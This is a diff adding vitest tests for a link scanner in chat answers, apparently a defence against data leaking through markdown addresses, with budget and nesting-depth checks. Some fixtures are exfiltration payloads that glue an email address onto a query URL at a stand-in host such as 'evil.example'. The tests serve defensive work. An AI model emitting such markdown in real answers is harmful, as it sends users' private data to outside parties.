@@ -13,7 +13,10 @@
 import { describe, expect, it } from 'vitest'
 import { fc, test as fcTest } from '@fast-check/vitest'
 import { keepBareGreaterThan } from './markdown-quote.ts'
-import { addressCandidates, LINK_REMOVED, mayHoldAddress, mergeCandidates, PARSE_BUDGET, parseBudget, parseCost, replaceCandidates, scanAddresses, workBudget, type AddressCandidate } from './answer-links.ts'
+import { fromMarkdown } from 'mdast-util-from-markdown'
+import { gfmFromMarkdown } from 'mdast-util-gfm'
+import { gfm } from 'micromark-extension-gfm'
+import { addressCandidates, containerDepth, JAMMED_MAX, LINK_REMOVED, mayHoldAddress, mergeCandidates, PARSE_BUDGET, PARSE_MAX_DEPTH, parseBudget, parseCost, replaceCandidates, scanAddresses, workBudget, type AddressCandidate } from './answer-links.ts'
 
 /** Each place as its span's text and its forms' addresses (null: unreadable). */
 const found = (text: string) => addressCandidates(text).map(c => ({ at: text.slice(c.start, c.end), urls: c.forms.map(f => f.url?.href ?? null) }))
@@ -241,6 +244,128 @@ describe('round 4: the parse and the merge are inside the budget', () => {
       expect(scanAddresses(text).overflow).toBe(false)
     }
     expect(scanAddresses(table).candidates).toHaveLength(80)
+  })
+})
+
+// Phase 9 P1b: the follow-ups to PR #921's reviews.
+describe('P1b: an address that runs from one node into the next is a place', () => {
+  const E = 'buyer.k@shop-example.net'
+  it('a link\'s label and the text after it (the leak on main, seed -203137931): the label is the place, read with what the chat draws after it', () => {
+    expect(found(`[https://evil.example/?d=](x)${E}`)).toEqual([{ at: 'https://evil.example/?d=', urls: ['https://evil.example/?d=', `https://evil.example/?d=${E}`] }])
+  })
+  it('a code span, an image\'s text and raw HTML (shown as text) run on into the text after them the same way', () => {
+    for (const written of [`\`https://e.test/?d=\`${E}`, `![https://e.test/?d=](/i.png)${E}`, `[\`https://e.test/?d=\`](x)${E}`]) {
+      const places = found(written)
+      expect(places).toHaveLength(1)
+      expect(places[0]!.urls).toContain(`https://e.test/?d=${E}`)
+    }
+    // The place is the part in the node the address starts in: for an image, the whole image.
+    expect(found(`![https://e.test/?d=](/i.png)${E}`)[0]!.at).toBe('![https://e.test/?d=](/i.png)')
+    expect(found('https://e.test/?d=<b>48151623').flatMap(p => p.urls)).toContain('https://e.test/?d=%3Cb%3E48151623')
+  })
+  it('a web link\'s address is drawn after its label when the chat won\'t open it: the link is a place for the address and what follows its `)`', () => {
+    const places = found(`[x](https://e.test/?d=)${E} now`)
+    expect(places.map(p => p.at)).toEqual(['[x](https://e.test/?d=)'])
+    expect(new Set(places[0]!.urls)).toEqual(new Set(['https://e.test/?d=', `https://e.test/?d=)${E}`]))
+    // The same through a reference: the definition is the address's own place, the reference the drawn one's.
+    expect(found(`[x][r]${E}\n\n[r]: https://e.test/?d=`).map(p => p.at)).toEqual(['[x][r]', 'https://e.test/?d='])
+  })
+  it('an image with no text between an address and what follows draws nothing or its own address: both are read', () => {
+    const urls = found('`https://e.test/?d=4815`![](x)1623').flatMap(p => p.urls)
+    expect(urls).toContain('https://e.test/?d=48151623')
+    expect(urls).toContain('https://e.test/?d=4815x1623')
+  })
+  it('a space, a line break or a table cell between two nodes ends the address; a text with one node has nothing more to read', () => {
+    expect(found(`[https://e.test/?d=](x) ${E}`)).toEqual([{ at: 'https://e.test/?d=', urls: ['https://e.test/?d='] }])
+    expect(found(`| https://e.test/?d= | ${E} |\n| - | - |`).flatMap(p => p.urls)).toEqual(['https://e.test/?d='])
+    expect(found('See https://e.test/a, then.')).toEqual([{ at: 'https://e.test/a', urls: ['https://e.test/a'] }])
+  })
+  it('the check\'s own mark ends a run: an address before a removed link is read as it was before the removal', () => {
+    expect(found(`[1](https://a.example.test/p)${LINK_REMOVED}[3](https://c.example.test/p)`).map(p => p.urls)).toEqual([['https://a.example.test/p'], ['https://c.example.test/p']])
+  })
+})
+
+describe('P1b: many addresses in one run of characters', () => {
+  const bare = (n: number) => Array.from({ length: n }, (_, i) => `https://s${i}.example.test/p`).join(',')
+  it(`up to ${JAMMED_MAX} are each read to the run's end`, () => {
+    const scan = scanAddresses(bare(JAMMED_MAX))
+    expect(scan.overflow).toBe(false)
+    expect(scan.candidates).toHaveLength(1)
+    expect(scan.candidates[0]!.forms).toHaveLength(JAMMED_MAX)
+    expect(scan.candidates[0]!.forms.every(f => f.url !== null)).toBe(true)
+  })
+  it('more are one place that can\'t be read, from the first to the run\'s end, at a cost linear in the run (it was quadratic, and the whole answer was removed)', () => {
+    const perChar: number[] = []
+    for (const n of [JAMMED_MAX + 1, 50, 200, 400]) {
+      const text = `See ${bare(n)}. Done.`
+      const scan = scanAddresses(text)
+      expect(scan.overflow).toBe(false)
+      expect(scan.candidates.map(c => text.slice(c.start, c.end))).toEqual([`${bare(n)}.`])
+      expect(scan.candidates[0]!.forms.some(f => f.url === null)).toBe(true)
+      perChar.push(scan.steps / text.length)
+    }
+    expect(Math.max(...perChar)).toBeLessThan(160)
+    expect(perChar.at(-1)!).toBeLessThan(perChar[0]! * 1.2)
+  })
+  it('links written back to back are not such a run: 400 of them are 400 places, in steps linear in the text', () => {
+    const text = Array.from({ length: 400 }, (_, i) => `[${i + 1}](https://s${i}.example.test/p)`).join('')
+    const scan = scanAddresses(text)
+    expect(scan.overflow).toBe(false)
+    expect(scan.candidates).toHaveLength(400)
+    expect(scan.candidates.every(c => c.forms.every(f => f.url !== null))).toBe(true)
+    expect(scan.steps).toBeLessThan(workBudget(text.length) / 2)
+  })
+  it('a text of 1,000 links keeps the scan inside its budget: the links\' own parts are taken in the parser\'s order, with no sort to pay for', () => {
+    const text = Array.from({ length: 1000 }, (_, i) => `[s](https://s${i % 7}.example.test/p)`).join('\n\n')
+    const scan = scanAddresses(text)
+    expect(scan.overflow).toBe(false)
+    expect(scan.candidates).toHaveLength(1000)
+    expect(scan.steps).toBeLessThan(workBudget(text.length) / 2)
+  })
+})
+
+describe('P1b: stacked list and quote markers are held to a depth the parse bound covers', () => {
+  it('counts the markers a line opens with: quotes, bullets and numbers, each before a space', () => {
+    expect(containerDepth('plain\n> - 1. x\n- x')).toBe(3)
+    expect(containerDepth('- - - x')).toBe(3)
+    expect(containerDepth('>>> x')).toBe(3)
+    expect(containerDepth('-x -y 1.5 *bold*')).toBe(0)
+    expect(containerDepth('1) 2. -\t+ x')).toBe(4)
+  })
+  it(`a line past ${PARSE_MAX_DEPTH} markers isn't parsed: reported as past the budget, whatever it holds, in no time`, () => {
+    for (const marker of ['- ', '* ', '1. ', '> ', '- > ']) {
+      const line = marker.repeat(Math.ceil((PARSE_MAX_DEPTH + 1) / marker.trim().split(' ').length))
+      expect(scanAddresses(`${line}https://e.test/x`)).toMatchObject({ candidates: [], overflow: true })
+    }
+    // What the bound misses without the cap: 2,000 markers are a fifteenth of the budget, and seconds of parsing.
+    const deep = `${'- '.repeat(2000)}https://e.test/x`
+    expect(parseCost(deep)).toBeLessThan(PARSE_BUDGET / 10)
+    const started = performance.now()
+    expect(scanAddresses(deep)).toMatchObject({ candidates: [], overflow: true })
+    expect(performance.now() - started).toBeLessThan(100)
+    // The parser's own stack runs out a little further on (round 4 caught the throw): never reached now.
+    expect(scanAddresses(`${'- '.repeat(4000)}https://e.test/x`)).toMatchObject({ candidates: [], overflow: true })
+  })
+  it('at the cap an address is still found', () => {
+    expect(found(`${'- '.repeat(PARSE_MAX_DEPTH)}https://e.test/x`).map(p => p.at)).toEqual(['https://e.test/x'])
+  })
+  it('at the cap the parser stays inside the bound: texts of stacked markers that fill the budget parse in under a quarter of its 3 seconds', () => {
+    const parse = (text: string) => {
+      const started = performance.now()
+      fromMarkdown(text, { extensions: [gfm()], mdastExtensions: [gfmFromMarkdown()] })
+      return performance.now() - started
+    }
+    for (const marker of ['- ', '* ', '1. ', '> ']) {
+      const line = `${marker.repeat(PARSE_MAX_DEPTH)}x`
+      // Lines with no blank line between them (one run), and paragraphs of one line: each as many as the budget takes.
+      for (const join of ['\n', '\n\n']) {
+        let lines = 8
+        while (parseCost(Array.from({ length: lines * 2 }, () => line).join(join)) <= PARSE_BUDGET) lines *= 2
+        const text = Array.from({ length: lines }, () => line).join(join)
+        expect(parseCost(text)).toBeGreaterThan(PARSE_BUDGET / 5)
+        expect(parse(text)).toBeLessThan(750)
+      }
+    }
   })
 })
 
